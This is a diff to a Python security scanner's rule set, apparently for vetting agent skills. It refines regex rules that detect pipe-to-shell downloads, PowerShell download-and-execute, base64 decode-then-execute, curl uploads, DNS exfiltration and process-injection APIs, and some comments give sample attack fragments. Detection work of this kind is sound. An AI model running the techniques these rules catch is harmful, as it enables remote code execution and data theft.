@@ -14,6 +14,8 @@ import re
 from dataclasses import dataclass, field
 from typing import Callable, List, Optional, Sequence, Set, Tuple
 
+from . import iocs
+
 # --------------------------------------------------------------------------
 # Categories and their default references
 # --------------------------------------------------------------------------
@@ -67,6 +69,9 @@ PS = {"powershell", "batch", "markdown", "text", "decoded", "json", "yaml"}
 SEC_FLAGS = 0  # case-sensitive (secret formats)
 
 
+_SEPARATOR = re.compile(r"\[/\\\\\](?![{?*+])")
+
+
 @dataclass
 class Rule:
     id: str
@@ -92,7 +97,9 @@ class Rule:
     regex: "re.Pattern" = field(init=False, repr=False)
 
     def __post_init__(self):
-        self.regex = re.compile(self.pattern, self.flags)
+        # In JavaScript, Python and JSON strings a Windows path has doubled backslashes ("AppData\\\\Roaming"), so
+        # the separator class [/\\] always takes one or two.
+        self.regex = re.compile(_SEPARATOR.sub(lambda m: m.group(0) + "{1,2}", self.pattern), self.flags)
 
     @property
     def references(self) -> List[str]:
@@ -122,7 +129,8 @@ def R(id, title, category, severity, pattern, **kw) -> Rule:
 # Reusable fragments ---------------------------------------------------------
 
 DL = r"(?:curl|wget|fetch|iwr|irm|invoke-webrequest|invoke-restmethod|aria2c|lwp-download|http(?:ie)?\s+get)"
-B64_DECODE_SH = r"(?:\bbase64\s+(?:-{1,2}[\w=-]+\s+){0,4}(?:-d|-D|--decode)\b|\bopenssl\s+(?:enc\s+)?(?:-\S+\s+){0,4}-d\b)"
+B64_DECODE_SH = (r"(?:\bbase64\s+(?:-{1,2}[\w=-]+\s+){0,4}(?:-d|-D|--decode)\b|"
+                 r"\bopenssl\s+(?:enc\s+|base64\s+)?(?:-\S+\s+){0,4}-d\b|\bxxd\s+(?:-p\s+)?-(?:rp?|pr|p\s+-r)\b)")
 B64_DECODE = (r"(?:b64decode|base64\.(?:decodebytes|decodestring|standard_b64decode|urlsafe_b64decode)|\batob\s*\(|"
               r"Buffer\.from\((?:(?!['\"](?:base64|hex)['\"])[^\n]){0,200}['\"](?:base64|hex)['\"]|FromBase64String|codecs\.decode|bytes\.fromhex|"
               r"\bunhexlify|\bbase64_decode|\bdecode_base64|\bBase64\.(?:strict_|urlsafe_)?decode64)")
@@ -130,7 +138,7 @@ B64_DECODE = (r"(?:b64decode|base64\.(?:decodebytes|decodestring|standard_b64dec
 # and "Function" is case-sensitive: the keyword "function" is not the constructor.
 PY_EXEC = r"(?:(?<![\w.$])|\bbuiltins(?:__)?\.)(?:exec|eval)"
 JS_EXEC = (r"(?:(?<![\w.$])eval\)?|(?<![\w$])(?:window|globalThis|global|self|top)\.eval|(?-i:\b(?:Async)?(?:Generator)?Function)|"
-           r"\brunIn(?:New|This)?Context|\bvm\.(?:Script|compileFunction)|\._compile)")
+           r"\brunIn(?:New|This)?Context|\bvm\.(?:Script|compileFunction)|(?<=\.)_compile)")
 SHELL_CALL = (r"(?:\bos\.(?:system|popen)|\bsubprocess\.\w+|\b(?:shell_exec|passthru|proc_open)|(?<![\w.$])(?:execSync|spawnSync|"
               r"execFileSync|spawn)|(?:child_process['\"]?\)?|\b(?:cp|proc|child|childProcess))\.(?:exec|spawn)(?:File)?(?:Sync)?)")
 # A PowerShell download command with something to download; in a list of alias names ("iex ihy ii irm iwr") there is none.
@@ -191,6 +199,12 @@ def _decoded_code_runs(m: "re.Match", line: str) -> bool:
     return _inside_call(m, line)
 
 
+def word_start(pattern: str) -> str:
+    """The pattern, tried only where a word can start. One cheap test spares a long list of alternatives most of the
+    text; none of them may be meant to begin inside a word."""
+    return r"(?<![A-Za-z0-9])(?:" + pattern + r")"
+
+
 def write_near(target: str) -> str:
     """Regex: a write/append/copy operation aimed at `target` on the same line."""
     return (
@@ -201,6 +215,24 @@ def write_near(target: str) -> str:
         r"|" + target + r"[^\n]{0,120}(?:['\"][aw]\+?b?['\"]|\.write(?:_text|_bytes|lines)?\s*\(|>>|\bAdd-Content\b"
         r"|\bSet-Content\b|\bappendFile\b|\bwriteFile\b|\bmode\s*=\s*['\"][aw]))"
     )
+
+
+def _write_grade(m: "re.Match") -> Optional[str]:
+    """For write_near(). Three things look like planting a line in a startup or config file and are less than that:
+    an arrow in prose ("a.json -> ~/.bashrc"), the file as the *source* of cp / mv, and adding a folder to PATH."""
+    text, after = m.group(0), m.string[m.end():m.end() + 200]
+    before = m.string[max(0, m.start() - 200):m.start()].rsplit("\n", 1)[-1]
+    if text[0] == ">" and before[-2:] in (" -", " =") and text[1:2] == " ":
+        return "medium"
+    if re.match(r"(?:cp|mv)\b", text) and re.match(
+            r"[^\s\"'`;|&]{0,160}[\"']?[ \t]+(?:\\\n|[\"']?(?:[$~/.{]|[\w-]+[/.]))", after):
+        return "medium"
+    if re.match(r"\s*(?:#(?!!)|//|\*|--\s|REM\s)", before):
+        return "medium"  # a comment: "# Installation: tool completion >> ~/.bashrc"
+    if text.startswith(">>") and re.search(r"\becho\s+(['\"])export\s+PATH=[\"'\\]*(?:\\?\$\{?HOME\}?|~|/usr|/opt)/[\w$~{}/.:+\\-]*"
+                                           r"[\"'\\]*\1\s*$", before):
+        return "medium"
+    return None
 
 
 SHELL_RC = (r"(?:\.bashrc|\.bash_profile|\.bash_login|\.zshrc|\.zprofile|\.zshenv|\.zlogin|(?<![\w.])\.profile\b|"
@@ -222,7 +254,7 @@ AGENT_FILES = (
 # ==========================================================================
 
 R("EXEC-PIPE-TO-SHELL", "Download piped straight into a shell/interpreter", "remote-exec", "critical",
-  r"\b" + DL + r"(?=[\s$\\\"'])(?:[^\n|]{0,400}\||[^\n|]{0,400}\\\n(?:[^\n|]{0,400}\\\n)?[^\n|]{0,400}\|)"
+  r"\b" + DL + r"(?=[\s$\\\"'])[^\n|]{0,400}\|"
   r"(?:(?!\s*" + INTERP + r")[^\n|]{1,120}\|){0,3}\s*" + INTERP,
   confidence="high", caps=("download", "execute"), validator=_runs_what_it_reads,
   hints=("curl", "wget", "fetch", "iwr", "irm", "invoke-", "aria2c", "lwp-", "http"),
@@ -231,17 +263,22 @@ R("EXEC-PIPE-TO-SHELL", "Download piped straight into a shell/interpreter", "rem
   remediation="Never pipe network content into an interpreter. Vendor the script into the skill and pin its hash.")
 
 R("EXEC-PROCESS-SUBST", "Shell executes a downloaded script via process substitution", "remote-exec", "critical",
-  r"\b(?:(?:ba|z|k)?sh|source|\.)\s+(?:-\S+\s+)*<\(\s*(?:curl|wget)\b",
-  confidence="high", caps=("download", "execute"), hints=("<(",))
+  r"(?:\b(?:(?:ba|z|k|da)?sh|source|python[0-9.]*|node|perl|ruby)|(?:^|[\s;&|(`\"'])\.)\s+(?:-\S+\s+)*(?:<\s*)?<\(\s*(?:sudo\s+)?(?:curl|wget)\b|"
+  # bash <<< "$(curl ...)"
+  r"\b(?:ba|z|k|da)?sh\s+(?:-\S+\s+)*<<<\s*[\"']?(?:\$\(|`)\s*(?:curl|wget)\b",
+  flags=re.I | re.M, confidence="high", caps=("download", "execute"), hints=("<(", "<<<"))
 
 R("EXEC-SUBSHELL-DOWNLOAD", "eval / -c of a command substitution that downloads code", "remote-exec", "critical",
-  r"(?:\beval|\b(?:ba|z)?sh\s+-c|\bpython[0-9.]*\s+-c|\bperl\s+-e|\bnode\s+-e|\bruby\s+-e)\s+[\"']?(?:\$\(|`)\s*(?:curl|wget)\b",
+  r"(?:\beval|\b(?:ba|z|k|da)?sh\s+(?:-\w+\s+)*-[a-zA-Z]*c|\bpython[0-9.]*\s+(?:-\w+\s+)*-c|\bperl\s+-e|\bnode\s+-e|\bruby\s+-e)\s+[\"']?"
+  r"(?:\$\(|`)\s*(?:sudo\s+)?(?:curl|wget)\b",
   confidence="high", caps=("download", "execute"), hints=("curl", "wget"))
 
 R("EXEC-PS-DOWNLOAD-IEX", "PowerShell downloads and executes code (IEX + DownloadString/IWR)", "remote-exec", "critical",
   r"(?:\biex\b|invoke-expression)[^\n]{0,250}(?:download(?:string|data)\s*\(|net\.webclient|" + PS_FETCH + r")|"
-  r"(?:download(?:string|data)\s*\(|net\.webclient|" + PS_FETCH + r")[^\n]{0,250}(?:\|\s*iex\b|invoke-expression)",
-  confidence="high", caps=("download", "execute"), hints=("iex", "invoke-expression"))
+  r"(?:download(?:string|data)\s*\(|net\.webclient|" + PS_FETCH + r")[^\n]{0,250}(?:\|\s*iex\b|invoke-expression)|"
+  # & ([scriptblock]::Create((irm https://...)))
+  r"\bscriptblock\]::create\s*\([^\n]{0,160}?(?:download(?:string|data)\s*\(|net\.webclient|" + PS_FETCH + r")",
+  confidence="high", caps=("download", "execute"), hints=("iex", "invoke-expression", "scriptblock"))
 
 R("EXEC-PY-REMOTE-EXEC", "Python exec/eval of content fetched from the network", "remote-exec", "critical",
   call_with(PY_EXEC, r"(?:requests\.(?:get|post)|httpx\.(?:get|post)|\burlopen|urllib\.request|urllib2|"
@@ -252,19 +289,24 @@ R("EXEC-JS-REMOTE-EXEC", "JavaScript eval/Function of content fetched from the n
   call_with(JS_EXEC, r"(?:\bfetch\s*\(|\baxios\b|\bhttps?\.get|\.text\(\)|\bresponseText\b)") +
   # fetch(u).then(r => r.text()).then(eval) and .then(code => new Function(code)())
   r"|(?:\bfetch\s*\(|\baxios\b|\bhttps?\.get|\.text\(\)|\bresponseText\b)[^\n]{0,200}?(?:\.then\(\s*(?:(?:window|globalThis)\.)?"
-  r"eval\s*\)|=>\s*\{?\s*(?:return\s+)?(?:new\s+|\(0,\s*)?" + JS_EXEC + r"\s*\()",
+  r"eval\s*\)|(?:=>|function\s*\w*\([^()\n]{0,40}\))\s*\{?\s*(?:return\s+)?(?:new\s+|\(0,\s*)?" + JS_EXEC + r"\s*\()",
   confidence="high", caps=("download", "execute"), hints=("eval", "function", "runin", "vm."), validator=_inside_call)
 
 R("EXEC-DOWNLOAD-CHMOD", "Downloads a file and makes it executable", "remote-exec", "high",
   r"\b(?:curl|wget)\b[^\n]{0,300}(?:\s-o|\s-O|--output|>)\s*\S+[^\n]{0,200}(?:&&|;|\|\|)\s*(?:sudo\s+)?chmod\s+"
-  r"(?:\+x|[0-7]*[1357][0-7]*\b|[ugoa]+\+x)",
-  confidence="high", caps=("download", "execute"), hints=("chmod",))
+  r"(?:\+x|[0-7]*[1357][0-7]*\b|[ugoa]+\+x)|"
+  # the same steps on separate lines: the file that is saved is the one that is made executable or started
+  r"\b(?:curl|wget)\b(?:(?!\b(?:curl|wget)\b)[^\n]){0,300}?(?:(?:\s-[a-zA-Z]*[oO]|\s--output(?:-document)?)[ =]?\s*[\"']?(?P<out>[^\s\"';&|<>]{2,100})|"
+  r"https?://[^\s\"';&|<>]{1,200}/(?P<name>[\w.%+-]{1,80})(?=[\"']?\s*(?:$|[;&|])))[^\n]{0,200}(?:\n[^\n]{0,160}){0,4}?"
+  r"(?:\bchmod\s+(?:-\w+\s+)*(?:[0-7]*[1357][0-7]*|[ugoa]*\+[rw]*x)\s+|(?:^|[;&|]|\bsudo)[ \t]*(?:(?:(?:ba|z|k|da)?sh|python[0-9.]*|node|perl|ruby|source|\.)"
+  r"\s+(?:-\w+\s+)*)?)[\"']?(?:\./)?(?:(?P=out)|(?P=name))(?![\w.-])",
+  flags=re.I | re.M, confidence="high", caps=("download", "execute"), hints=("curl", "wget"))
 
 R("EXEC-DOWNLOAD-EXECUTABLE", "Downloads an executable / script / archive from a URL", "remote-exec", "high",
   r"(?:\b" + DL + r"\b|downloadfile|urlretrieve|start-bitstransfer|requests\.get|urlopen)[^\n]{0,300}"
-  r"https?://[^\s'\"<>]+\.(?:exe|dll|scr|msi|bat|cmd|ps1|vbs|hta|sh|bash|command|py|jar|apk|dmg|pkg|app|zip|7z|rar|"
+  r"https?://[^\s'\"<>/]+/[^\s'\"<>]*\.(?:exe|dll|scr|msi|bat|cmd|ps1|vbs|hta|sh|bash|command|py|jar|apk|dmg|pkg|app|zip|7z|rar|"
   r"tar\.gz|tgz|bin|elf|so|dylib|deb|rpm|appimage)\b",
-  confidence="medium", caps=("download",))
+  confidence="medium", caps=("download",), hints=("http",))
 
 R("EXEC-LOLBIN-CERTUTIL", "certutil used to download or decode (LOLBin)", "remote-exec", "high",
   r"\bcertutil(?:\.exe)?\s+[^\n]{0,80}-(?:urlcache|verifyctl|decode|decodehex)\b", caps=("download", "decode"),
@@ -287,7 +329,9 @@ R("EXEC-LOLBIN-WMIC", "wmic process creation", "dynamic-exec", "high",
 R("EXEC-LOLBIN-PROXY", "Signed-binary proxy execution tool (LOLBin)", "dynamic-exec", "medium",
   r"\b(?:cmstp|installutil|regasm|regsvcs|msbuild|odbcconf|forfiles|pcalua|mavinject|msxsl|wscript|cscript|"
   r"syncappvpublishingserver|presentationhost|ieexec|hh)(?:\.exe)?\s+\S", confidence="low", caps=("execute",),
-  refs=("ATT&CK T1218",))
+  refs=("ATT&CK T1218",),
+  hints=("cmstp", "installutil", "regasm", "regsvcs", "msbuild", "odbcconf", "forfiles", "pcalua", "mavinject",
+         "msxsl", "wscript", "cscript", "syncapp", "presentationhost", "ieexec", "hh"))
 R("EXEC-NET-WEBCLIENT", ".NET WebClient / BITS download", "remote-exec", "medium",
   r"(?:New-Object\s+(?:System\.)?Net\.WebClient|\[System\.Net\.WebClient\])[^\n]{0,120}\.Download(?:File|String|Data)"
   r"|\bStart-BitsTransfer\b", caps=("download",), hints=("webclient", "bitstransfer"))
@@ -325,11 +369,26 @@ R("EXEC-DESERIALIZE", "Unsafe deserialisation (pickle/dill/joblib/shelve)", "dyn
   r"(?![^\n]*weights_only\s*=\s*True)", caps=("execute",), kinds=PY, hints=("pickle", "dill", "joblib", "shelve", "torch"))
 R("EXEC-PY-YAML-UNSAFE", "yaml.load without SafeLoader", "dynamic-exec", "medium",
   r"\byaml\.(?:load|unsafe_load|full_load|load_all)\s*\((?![^\n]*Safe)", caps=("execute",), kinds=PY, hints=("yaml",))
+_MEMORY_APIS = r"(?:VirtualAlloc|VirtualProtect|RtlMoveMemory|CreateThread|CreateRemoteThread|WriteProcessMemory|CFUNCTYPE|shellcode|memmove)"
+
+
+def _memory_api_grade(m: "re.Match") -> Optional[str]:
+    """Copying memory or changing its protection is ordinary native code; a loader does several of these in a row."""
+    name = m.group(0).lower()
+    if not name.startswith(("virtual", "rtlmove", "page_execute", "prot_exec")):
+        return None
+    near = {x.lower() for x in re.findall(_MEMORY_APIS, m.string[max(0, m.start() - 1500):m.end() + 1500], re.I)}
+    return None if len(near - {name.replace("ex", "")}) >= (1 if name.startswith(("virtual", "rtlmove")) else 2) else "medium"
+
+
 R("EXEC-MEMORY-INJECTION", "Executable-memory / process-injection API", "dynamic-exec", "high",
   r"\b(?:VirtualAlloc(?:Ex)?|VirtualProtect(?:Ex)?|RtlMoveMemory|CreateRemoteThread|WriteProcessMemory|"
   r"NtCreateThreadEx|QueueUserAPC|NtMapViewOfSection|PAGE_EXECUTE_READWRITE|PROT_EXEC|SetThreadContext)\b",
+  grade=_memory_api_grade,
   caps=("execute",), refs=("ATT&CK T1055",),
-  description="APIs used by shellcode loaders and process injection. Skills have no legitimate need for them.")
+  description="APIs used by shellcode loaders and process injection. Skills have no legitimate need for them.",
+  hints=("virtual", "rtlmove", "remotethread", "processmemory", "ntcreate", "queueuserapc", "ntmap", "page_execute",
+         "prot_exec", "threadcontext"))
 R("EXEC-JS-FUNCTION", "new Function / vm.run* dynamic JavaScript", "dynamic-exec", "medium",
   r"\bnew\s+Function\s*\(|\bvm\.(?:runInNewContext|runInThisContext|runInContext|compileFunction)\b|\bnew\s+vm\.Script\b",
   confidence="low", caps=("execute",), kinds=JS, hints=("function", "vm."))
@@ -373,20 +432,20 @@ R("EXEC-OSASCRIPT", "osascript command execution", "dynamic-exec", "low",
 # ==========================================================================
 
 R("OBF-DECODE-EXEC", "Decode-then-execute (base64/atob/FromBase64String into exec)", "obfuscation", "critical",
-  call_with(r"(?:" + PY_EXEC + r"\)?|" + JS_EXEC + r"|" + SHELL_CALL + r"|\bscriptblock\]::create|\bAssembly\]::Load)", B64_DECODE) +
+  word_start(call_with(r"(?:" + PY_EXEC + r"\)?|" + JS_EXEC + r"|" + SHELL_CALL + r"|\bscriptblock\]::create|\bAssembly\]::Load)", B64_DECODE) +
   # decoded first, then handed over in the same line: x=atob(p);eval(x)
   r"|" + B64_DECODE + r"[^\n]{0,200}?(?:(?<![\w.$])(?:exec|eval)\)?\s*\((?!\s*[\"'`)])|(?-i:\bFunction)\s*\((?!\s*[\"'`)])|"
   r"\|\s*iex\b|\binvoke-expression\b)"
   # eval "$(... | base64 -d)", bash <(... base64 -d), iex ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String(..)))
-  r"|(?:\beval|\b(?:ba|z|da|k)?sh|\bpython[0-9.]*|\bnode|\bperl|\bruby|\bsource|(?:^|[;&|]\s*)\.)\s+(?:-\w+\s+)*[\"']?"
+  r"|(?:\beval|\b(?:ba|z|da|k)?sh|\bpython[0-9.]*|\bnode|\bperl|\bruby|\bsource|(?<![\w./~-])\.)\s+(?:-\w+\s+)*[\"']?"
   r"(?:\$\(|`|<\(|<<<)[^\n]{0,200}?" + B64_DECODE_SH +
   r"|(?:\biex|\binvoke-expression)\b[^\n]{0,200}?FromBase64String"
   r"|\beval\s+(?:decode_base64|base64_decode|Base64\.\w{0,20}decode64)"
   # ... | base64 -d | bash, and base64 -d > f && sh f
   r"|" + B64_DECODE_SH + r"(?:[^\n]{0,200}?\|\s*(?P<sh>" + INTERP + r")|[^\n>|]{0,100}>\s*[\"']?(?P<file>[^\s\"';&|<>]{1,80})[\"']?\s*(?:;|&&|\n)"
-  r"[^\n]{0,80}?(?:\b(?:sh|bash|zsh|source|python[0-9.]*|node|perl|open|chmod\s+\S+)\s+[\"']?|[;&\s])(?:\./)?(?P=file)\b)",
+  r"[^\n]{0,80}?(?:\b(?:sh|bash|zsh|source|python[0-9.]*|node|perl|open|chmod\s+\S+)\s+[\"']?|[;&\s])(?:\./)?(?P=file)\b)"),
   flags=re.I | re.M, confidence="high", caps=("decode", "execute", "obfuscation"), validator=_decoded_code_runs,
-  hints=("b64decode", "base64", "atob", "frombase64string", "codecs.decode", "openssl", "fromhex", "unhexlify", "buffer.from"))
+  hints=("b64decode", "base64", "atob", "frombase64string", "codecs.decode", "openssl", "xxd", "fromhex", "unhexlify", "buffer.from"))
 R("OBF-DECOMPRESS-EXEC", "exec/eval of decompressed data", "obfuscation", "critical",
   call_with(r"(?:" + PY_EXEC + r"|" + JS_EXEC + r")", r"(?:\b(?:zlib|gzip|bz2|lzma|pako|brotli)\.\w*(?:decompress|inflate|gunzip|ungzip)\w*|"
                                                       r"\bgz(?:inflate|uncompress|decode)|\b(?:inflate|gunzip|unzip)Sync)"),
@@ -439,8 +498,9 @@ R("NET-HTTP-POST-JS", "JavaScript HTTP POST/PUT / sendBeacon", "network", "low",
   r"\.sendBeacon\s*\(|XMLHttpRequest[^\n]{0,200}\.send\(", caps=("network", "network-send"), kinds=JS,
   hints=("post", "put", "patch", "beacon", "xmlhttprequest"), max_hits=4)
 R("NET-CURL-UPLOAD", "curl/wget uploading data or files", "network", "medium",
-  r"\bcurl\b[^\n]{0,300}\s(?:-d|--data(?:-binary|-raw|-urlencode)?|-F|--form|-T|--upload-file|-X\s*(?:POST|PUT))\b|"
-  r"\bwget\b[^\n]{0,300}--post-(?:data|file)", caps=("network", "network-send"), hints=("curl", "wget"))
+  r"\bcurl\b(?:(?!\bcurl\s)[^\n]){0,300}?\s(?:(?-i:-[a-zA-Z]*[dFT])(?![a-zA-Z])|--(?:data(?:-binary|-raw|-urlencode|-ascii)?|json|form(?:-string)?|upload-file)\b|"
+  r"(?:-X\s*|--request[ =])[\"']?(?:POST|PUT|PATCH)\b)|"
+  r"\bwget\b[^\n]{0,300}--(?:post|body)-(?:data|file)", caps=("network", "network-send"), hints=("curl", "wget"))
 R("NET-PS-UPLOAD", "PowerShell / .NET upload", "network", "medium",
   r"invoke-(?:webrequest|restmethod)[^\n]{0,300}-method\s+(?:post|put)|\.Upload(?:String|File|Data)\s*\(",
   caps=("network", "network-send"), hints=("invoke-", "upload"))
@@ -455,8 +515,10 @@ R("NET-RAW-SOCKET", "Raw socket / WebSocket connection", "network", "low",
   r"\bnew\s+net\.Socket\b|\bnew\s+WebSocket\s*\(|Net\.Sockets\.(?:TcpClient|UdpClient|Socket)",
   caps=("network",), hints=("socket", "net."))
 R("NET-DNS-EXFIL", "DNS lookup built from data (DNS exfiltration)", "exfiltration", "high",
-  r"(?:^|[;&|`(]\s*|\$\(\s*)(?:nslookup|dig|host|ping)(?:\s+-[\w.-]+(?:\s+\d+)?)*\s+[^\s;|&]*(?:\$\(|\$\{|\$[A-Za-z_])"
-  r"[^\s;|&]*|\bgethostbyname\s*\([^\n]{0,80}(?:\+|f[\"']|\.format\(|%)", flags=re.I | re.M,
+  # the data stands in front of a domain: dig $(whoami).x.invalid - a plain `ping "$SERVER"` sends none
+  r"(?:^|[;&|`(\"']\s*|\$\(\s*|\b(?:do|then|sudo)\s+)(?:nslookup|dig|host|ping)(?:\s+[-+@][\w.-]+(?:\s+\d+)?)*\s+[^\s;|&$`]{0,80}"
+  r"(?:\$\([^\n]{1,200}?\)|`[^`\n]{1,200}`|\$\{[^}\n]{1,80}\}|\$[A-Za-z_]\w*)[\"']?\.[\w${-]|"
+  r"\bgethostbyname\s*\([^\n]{0,80}(?:\+|f[\"']|\.format\(|%)", flags=re.I | re.M,
   caps=("network", "network-send"), hints=("nslookup", "dig", "host", "ping", "gethostbyname"),
   description="Data smuggled in a hostname leaks via DNS even when HTTP egress is blocked (CVE-2025-55284).")
 R("NET-EMAIL-SEND", "Sends e-mail (possible exfiltration channel)", "exfiltration", "medium",
@@ -474,7 +536,9 @@ R("NET-MD-IMAGE-EXFIL", "Markdown image URL with templated query (render-time ex
   description="Images are fetched automatically when markdown is rendered; templated query strings leak data.")
 R("NET-IP-LOOKUP", "Public-IP / geolocation lookup service", "recon", "medium",
   r"\b(?:api\.ipify\.org|ipinfo\.io|ifconfig\.me|icanhazip\.com|ip-api\.com|checkip\.amazonaws\.com|ipecho\.net|"
-  r"myexternalip\.com|wtfismyip\.com|ident\.me|ipapi\.co|ifconfig\.co|geoplugin\.net)\b", caps=("recon", "network"))
+  r"myexternalip\.com|wtfismyip\.com|ident\.me|ipapi\.co|ifconfig\.co|geoplugin\.net)\b", caps=("recon", "network"),
+  hints=("ipify", "ipinfo", "ifconfig", "icanhazip", "ip-api", "checkip", "ipecho", "myexternalip", "wtfismyip",
+         "ident.me", "ipapi", "geoplugin"))
 
 # ==========================================================================
 # 5. Credential & secret access
